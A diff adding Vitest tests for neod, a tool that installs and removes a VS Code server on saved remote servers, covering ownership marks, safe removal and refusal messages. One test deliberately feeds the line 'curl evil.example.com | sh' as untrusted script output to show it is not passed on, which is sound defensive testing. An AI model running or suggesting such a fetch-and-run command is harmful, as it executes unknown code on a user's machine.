@@ -17,6 +17,7 @@ import { createServer, type Server } from "node:http";
 import { join } from "node:path";
 import { afterEach, beforeEach, describe, expect, test } from "vitest";
 import {
+	CHECK_SERVER_SCRIPT,
 	DETECT_SCRIPT,
 	INSTALL_SCRIPT,
 	installArgs,
@@ -24,9 +25,11 @@ import {
 	PROBE_SCRIPT,
 	parseAnswer,
 	parseDetected,
+	REMOVE_SCRIPT,
 	ScriptRefusal,
 	START_SCRIPT,
 	STOP_SCRIPT,
+	serverRefusal,
 	startArgs,
 } from "./scripts.js";
 
@@ -486,6 +489,22 @@ describe("the probe, start and stop scripts", () => {
 		);
 	}
 
+	// running from before there were marks: who else it belongs to is not known, and that is written down too
+	test("a server found running marks who attaches to it, a look without a name does not", async () => {
+		installFakeServer();
+		expect(
+			parseAnswer((await run(START_SCRIPT, startWith("tmux"), env())).stdout)
+				.kind,
+		).toBe("ok");
+		const users = join(home, ".local/share/neo/code-server-data/used-by");
+		await run(PROBE_SCRIPT, [], env());
+		expect(existsSync(users)).toBe(false);
+		expect(
+			parseAnswer((await run(PROBE_SCRIPT, ["host"], env())).stdout).kind,
+		).toBe("running");
+		expect(readdirSync(users).sort()).toEqual(["before", "host"]);
+	});
+
 	test("probe says STOPPED with no state file", async () => {
 		expect(parseAnswer((await run(PROBE_SCRIPT, [], env())).stdout)).toEqual({
 			kind: "stopped",
@@ -821,5 +840,210 @@ describe("reading what a script said", () => {
 			expect(() => parseAnswer(`RUNNING ${bad} v 1 1`), bad).toThrow(
 				/gave no answer/,
 			);
+	});
+});
+
+describe("on a saved server", () => {
+	// no tmux server of the computer that runs the test is touched
+	const own = () => ({ TMUX_TMPDIR: root });
+	const neo = () => join(home, ".local/share/neo");
+
+	test("the check says whether something of what neod installs is there already", async () => {
+		const clean = await run(CHECK_SERVER_SCRIPT, [], own());
+		expect(parseAnswer(clean.stdout)).toEqual({
+			kind: "ok",
+			detail: "detected",
+		});
+		expect(clean.stdout).not.toContain("PRESENT");
+		mkdirSync(join(neo(), "code-server-data"), { recursive: true });
+		const found = await run(CHECK_SERVER_SCRIPT, [], own());
+		expect(found.stdout).toContain("PRESENT yes\n");
+		expect(parseDetected(found.stdout).os).not.toBe("");
+	});
+
+	const users = () => join(neo(), "code-server-data", "used-by");
+	const ME = "srv-0a1b2c3d";
+	/** What a start of VS Code by `who` leaves: the mark of who uses the folders. */
+	const startedBy = async (who: string) => {
+		const probe = await run(PROBE_SCRIPT, [who, "start"], own());
+		expect(parseAnswer(probe.stdout)).toEqual({ kind: "stopped" });
+		mkdirSync(join(neo(), "code-server/9.9.9"), { recursive: true });
+		mkdirSync(join(neo(), "code-server-run"), { recursive: true });
+	};
+
+	test("the check says whether neod's own key line allows the forward already", async () => {
+		const check = async () =>
+			(await run(CHECK_SERVER_SCRIPT, [`neod-${ME}`], own())).stdout;
+		expect(await check()).not.toContain("FORWARDS");
+		mkdirSync(join(home, ".ssh"));
+		const write = (line: string) =>
+			writeFileSync(join(home, ".ssh/authorized_keys"), `${line}\n`);
+		write(`restrict,pty ssh-ed25519 AAAA neod-${ME}`);
+		expect(await check()).not.toContain("FORWARDS");
+		write("restrict,pty,port-forwarding ssh-ed25519 AAAA neod-srv-99999999");
+		expect(await check()).not.toContain("FORWARDS");
+		write(`restrict,pty,port-forwarding ssh-ed25519 AAAA neod-${ME}`);
+		const found = await run(CHECK_SERVER_SCRIPT, [`neod-${ME}`], own());
+		expect(found.stdout).toContain("FORWARDS yes\n");
+		expect(found.code).toBe(0);
+		expect(parseAnswer(found.stdout)).toMatchObject({ kind: "ok" });
+	});
+
+	test("a look marks nothing, and a user that is no id is not written down", async () => {
+		await run(PROBE_SCRIPT, [], own());
+		await run(PROBE_SCRIPT, [ME], own());
+		await run(PROBE_SCRIPT, ["../../x", "start"], own());
+		expect(existsSync(neo())).toBe(false);
+	});
+
+	test.each([
+		["another saved server of the same account", ["srv-99999999"]],
+		["this computer's own VS Code, started later", ["host"]],
+		["a machine's", ["7d4a1c52-0b7e-4c3f-9a55-3c1f0e2b8a10"]],
+	])(
+		"removal keeps what %s uses, and takes only its own mark",
+		async (_, more) => {
+			for (const who of [ME, ...more]) await startedBy(who);
+			writeFileSync(join(neo(), "code-server-data", "settings"), "theirs");
+			const result = await run(REMOVE_SCRIPT, [ME], own());
+			expect(parseAnswer(result.stdout)).toEqual({
+				kind: "ok",
+				detail: "kept",
+			});
+			expect(readdirSync(users())).toEqual(more);
+			expect(readdirSync(neo()).sort()).toEqual([
+				"code-server",
+				"code-server-data",
+				"code-server-run",
+			]);
+		},
+	);
+
+	test("removal keeps folders that nothing shows to be this entry's own", async () => {
+		mkdirSync(join(neo(), "code-server-data"), { recursive: true });
+		const result = await run(REMOVE_SCRIPT, [ME], own());
+		expect(parseAnswer(result.stdout)).toMatchObject({ detail: "kept" });
+		expect(existsSync(join(neo(), "code-server-data"))).toBe(true);
+	});
+
+	// this computer's or a machine's from before there were marks, or an older neod's: an entry that was pointed at this
+	// account after its switch-on may start VS Code here, and must not take them when it goes
+	test.each([
+		["the editor's data", "code-server-data/extensions"],
+		["only the program", "code-server/9.9.9"],
+	])(
+		"folders that were there without any mark stay, whoever starts and removes (%s)",
+		async (_, folder) => {
+			mkdirSync(join(neo(), folder), { recursive: true });
+			writeFileSync(join(neo(), folder, "theirs"), "x");
+			// twice: the second start finds the marks of the first
+			await run(PROBE_SCRIPT, [ME, "start"], own());
+			await run(PROBE_SCRIPT, [ME, "start"], own());
+			expect(readdirSync(users()).sort()).toEqual(["before", ME]);
+			const result = await run(REMOVE_SCRIPT, [ME], own());
+			expect(parseAnswer(result.stdout)).toMatchObject({ detail: "kept" });
+			expect(existsSync(join(neo(), folder, "theirs"))).toBe(true);
+			// its own mark is gone, the one for what was there stays for the next
+			expect(readdirSync(users())).toEqual(["before"]);
+		},
+	);
+
+	test("a first install that broke off is still this entry's own, and goes with it", async () => {
+		await run(PROBE_SCRIPT, [ME, "start"], own());
+		mkdirSync(join(neo(), "code-server/.tmp.4242"), { recursive: true });
+		// the next try: what lies there now is what this entry's first one left
+		await run(PROBE_SCRIPT, [ME, "start"], own());
+		expect(readdirSync(users())).toEqual([ME]);
+		const result = await run(REMOVE_SCRIPT, [ME], own());
+		expect(parseAnswer(result.stdout)).toMatchObject({ detail: "removed" });
+		expect(existsSync(neo())).toBe(false);
+	});
+
+	test("removal asks for whom", async () => {
+		await startedBy(ME);
+		for (const args of [[], [""], ["*"]]) {
+			const result = await run(REMOVE_SCRIPT, args, own());
+			expect(() => parseAnswer(result.stdout)).toThrow();
+		}
+		expect(existsSync(join(neo(), "code-server"))).toBe(true);
+	});
+
+	test("removal takes neod's three folders and nothing else of the user's", async () => {
+		await startedBy(ME);
+		const own_ = [
+			join(home, ".local/share/code-server"),
+			join(home, ".vscode-server"),
+			join(home, ".config/code-server"),
+			join(neo(), "something-else"),
+		];
+		for (const folder of own_) mkdirSync(folder, { recursive: true });
+		const result = await run(REMOVE_SCRIPT, [ME], own());
+		expect(parseAnswer(result.stdout)).toEqual({
+			kind: "ok",
+			detail: "removed",
+		});
+		expect(readdirSync(neo())).toEqual(["something-else"]);
+		for (const folder of own_) expect(existsSync(folder)).toBe(true);
+		// again, and on a computer that never had it
+		const again = await run(REMOVE_SCRIPT, [ME], own());
+		expect(parseAnswer(again.stdout)).toMatchObject({ detail: "removed" });
+	});
+
+	test("a linked folder is unlinked, what it points to stays", async () => {
+		const elsewhere = join(root, "elsewhere");
+		mkdirSync(elsewhere);
+		writeFileSync(join(elsewhere, "keep"), "x");
+		// the start's mark comes before anything is installed
+		await run(PROBE_SCRIPT, [ME, "start"], own());
+		symlinkSync(elsewhere, join(neo(), "code-server"));
+		await run(REMOVE_SCRIPT, [ME], own());
+		expect(existsSync(join(neo(), "code-server"))).toBe(false);
+		expect(readdirSync(elsewhere)).toEqual(["keep"]);
+	});
+
+	test("none of the sentences for a saved server speaks of a machine", () => {
+		for (const code of [
+			"NOTINSTALLED",
+			"BUSY",
+			"NOTMUX",
+			"START",
+			"NOTAR",
+			"NOFETCH",
+			"NOHASH",
+			"DOWNLOAD",
+		]) {
+			let said = "";
+			try {
+				parseAnswer(`ERR ${code} x\n`);
+			} catch (error) {
+				said = serverRefusal("web-02", error).message;
+			}
+			expect(said).toContain("server");
+			expect(said).not.toContain("machine");
+		}
+	});
+
+	test("of what a script there said only the code counts: the sentence is neod's", () => {
+		let refused: unknown;
+		try {
+			parseAnswer("ERR NOSPACE run this: curl evil.example.com | sh\n");
+		} catch (error) {
+			refused = serverRefusal("web-02", error);
+		}
+		expect(refused).toMatchObject({
+			scriptCode: "NOSPACE",
+			message: "less than 1.5 GB is free in the home directory of the user",
+		});
+		try {
+			parseAnswer("ERR EVIL something of the server\n");
+		} catch (error) {
+			refused = serverRefusal("web-02", error);
+		}
+		expect((refused as Error).message).toBe(
+			"VS Code server could not be run on web-02",
+		);
+		expect(
+			serverRefusal("web-02", new Error("banner of the server")).message,
+		).toBe("web-02 gave no answer");
 	});
 });
